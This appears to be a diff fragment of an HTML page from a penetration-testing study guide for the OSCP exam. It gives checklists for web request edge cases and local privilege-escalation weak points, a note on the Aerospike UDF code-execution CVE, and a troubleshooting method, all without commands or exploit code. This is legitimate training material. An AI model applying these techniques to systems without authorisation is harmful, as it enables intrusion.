+<p>Confirm the edition and version first — Enterprise and patched Community builds behave differently, and the UDF mechanism runs code as the <em>service</em> account, not root. Verify the version maps to the CVE before running anything, prefer the standalone PoC or the manual UDF route over Metasploit on the exam, and record the exact command and callback. <a href="https://aerospike.com/docs/database/tools/asinfo">Aerospike asinfo/protocol documentation</a> · <a href="https://github.com/b4ny4n/CVE-2020-13151">Original UDF research and implementation</a>. A closed text-info port does not rule out the service or vulnerability.</p></div></details>
+<p>Use <a href="services.html">Services</a> for the full common-port playbooks. A port number is a routing hint, not proof of the protocol.</p>
+</div></details>
+<details class="deep-dive"><summary id="nav-web-edge-case-sweep">Web edge-case sweep <span class="tag second">NICHE</span></summary><div class="details-body">
+<ul>
+<li>Duplicate parameters, array/object shapes, HTTP verb differences and method-override headers.</li>
+<li>Content-type swapping between form, JSON, XML and multipart while holding semantics constant.</li>
+<li>Path normalization: encoded separators/dots, trailing delimiters, case, alternate base paths and versioned APIs.</li>
+<li><code>Host</code>, forwarded-host/proto/IP headers, absolute URLs and trust-boundary differences.</li>
+<li>Swagger/OpenAPI, WSDL/SOAP, WebSockets/SSE, gRPC reflection, CGI/SSI, source maps and lazy-loaded chunks.</li>
+</ul>
+<p>Keep one known-valid request, mutate one boundary, and compare status, length, structure, timing and side effect. The <a href="web-manual.html">manual workbench</a> provides the full reasoning loop.</p>
+</div></details>
+<details class="deep-dive"><summary id="nav-local-oddities-sweep">Local oddities sweep <span class="tag second">NICHE</span></summary><div class="details-body">
+<ul>
+<li>ACLs that differ from mode bits; parent-directory replacement; systemd drop-ins and environment files.</li>
+<li>Loader/RPATH/RUNPATH and language module/import paths used by a privileged consumer.</li>
+<li>Wildcard expansion, archive/backup scripts, logrotate, shell startup, tmux/screen and agent sockets.</li>
+<li>Polkit/D-Bus, privileged Unix sockets, NFS identity mapping, dangerous groups, container boundary crossings.</li>
+<li>Permission drift in copied configs, old deployments, recovery folders and backup trees.</li>
+</ul>
+</div></details>
+<h2 id="stuck">Ten-minute second pass</h2>
+<div class="stage-list">
+<div class="stage"><div><h3 id="nav-re-read-the-evidence">Re-read the evidence</h3><p>List only confirmed names, ports, identities, capabilities, writable objects, routes and error differences.</p></div></div>
+<div class="stage"><div><h3 id="nav-choose-one-changed-state">Choose one changed state</h3><p>Hostname, credential, shell, group, admin result, ticket, certificate or route. Re-run only its reset row.</p></div></div>
+<div class="stage"><div><h3 id="nav-use-one-independent-interface">Use one independent interface</h3><p>NetExec → native client; automated enum → built-in command; remote result → local observation.</p></div></div>
+<div class="stage"><div><h3 id="nav-trace-one-privileged-consumer">Trace one privileged consumer</h3><p>Follow its executable, arguments, config, working directory, child commands, modules and trigger.</p></div></div>
+<div class="stage"><div><h3 id="nav-open-one-niche-drawer">Open one niche drawer</h3><p>Select it from observed technology or port evidence—never run every niche test indiscriminately.</p></div></div>
+<div class="stage"><div><h3 id="nav-rotate-with-a-handoff-note">Rotate with a handoff note</h3><p>Record the strongest observation, failed hypothesis, and exact next test so returning costs no memory.</p></div></div>
+</div>
+<h2 id="nav-verification-sources">Verification sources</h2>
+<ul class="source-list">
+<li><a href="https://help.offsec.com/hc/en-us/articles/38543335188756-OSCP-Body-of-knowledge">OffSec OSCP Body of Knowledge</a> — expected service, host and AD enumeration concepts.</li>
+<li><a href="https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide">OSCP Exam Guide</a> and <a href="https://help.offsec.com/hc/en-us/articles/4412170923924-OSCP-Exam-FAQ">Exam FAQ</a> — feature restrictions and named-tool guidance.</li>
+<li><a href="https://bloodhound.specterops.io/collect-data/ce-collection/sharphound">SharpHound CE documentation</a> — default collection and session collection behavior.</li>
+<li><a href="https://learn.microsoft.com/en-us/sysinternals/downloads/accesschk">Microsoft Sysinternals AccessChk</a> — files, Registry, services, processes, shares, pipes and object permissions.</li>
+<li><a href="https://www.samba.org/samba/docs/current/man-html/rpcclient.1.html">Samba rpcclient manual</a> — RPC transports, authentication and SAMR/LSA commands.</li>
+</ul>
+<details class="page-information" data-layout-ui=""><summary>Page information &amp; tool review</summary><div class="page-help-body"><div class="maturity-banner" role="note" data-maturity="REFERENCE" aria-label="Page maturity: REFERENCE. Original OSCP page: legality + internal-consistency + primary-source reviewed (verification-report.md 2026-10-04). — Not lab-executed. Not independently accuracy-reviewed for correctness; not proven against a real or exam-like target." style="margin:.4rem 0 1.1rem;display:flex;gap:.5rem;align-items:baseline;flex-wrap:wrap"><span class="study-badge">Maturity: REFERENCE</span><span class="maturity-basis" style="font-size:.8rem;color:var(--dim)">Original OSCP page: legality + internal-consistency + primary-source reviewed (verification-report.md 2026-10-04). — Not lab-executed. Not independently accuracy-reviewed for correctness; not proven against a real or exam-like target.</span></div>
+<p class="oscp-safety-inline" role="note"><strong>OSCP tool check:</strong> Before using any command, classify the <em>specific function</em> against current OffSec restrictions. Spoofing, poisoning, automated exploitation and AI assistance are not exam-permitted; tool names alone are not approvals. <a href="oscp-tool-safety.html?study=pen200">OSCP tool safety &amp; correctness matrix</a> · <a href="https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide">Official guide</a>.</p>
+</div></details><div class="foot">Enumeration workflow and command syntax reviewed 2026-09-17; policy boundary re-audited 2026-09-19. Verify installed-tool help and current OffSec policy before exam use. Static page; no data is sent; preferences may be saved in this browser.</div>
+</main>
+<script src="resilience.js"></script><script src="storage.js"></script>
+<script src="scope.js"></script>
+<script src="reference.js"></script>
+<a aria-label="Back to page start" class="back-top" href="#main-content">↑ Page start</a>
+<script src="sitemap.js"></script>
+
+<script src="study-registry.js"></script><script src="study-core.js"></script><script src="study-modes.js"></script><script src="study-index.js"></script><script src="navigation.js"></script><script src="interface-enhancements.js"></script><script src="study-progress.js"></script>
+<script src="copy.js"></script>
+<script src="fill.js"></script>
+<script src="collapse.js"></script>
+<script src="codeface.js"></script>
+</body></html>
